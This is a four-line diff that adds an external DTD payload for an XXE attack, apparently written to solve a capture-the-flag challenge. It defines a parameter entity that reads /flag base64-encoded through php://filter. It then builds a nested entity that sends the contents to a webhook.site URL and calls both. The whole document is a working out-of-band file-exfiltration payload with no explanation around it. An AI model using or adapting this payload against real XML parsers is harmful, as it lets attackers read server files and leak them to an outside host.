@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/flag">
+<!ENTITY % eval "<!ENTITY % exfil SYSTEM 'https://webhook.site/3dd8373d-97d9-477c-979f-d92f14105c14?data=%file;'>">
+%eval;
+%exfil;
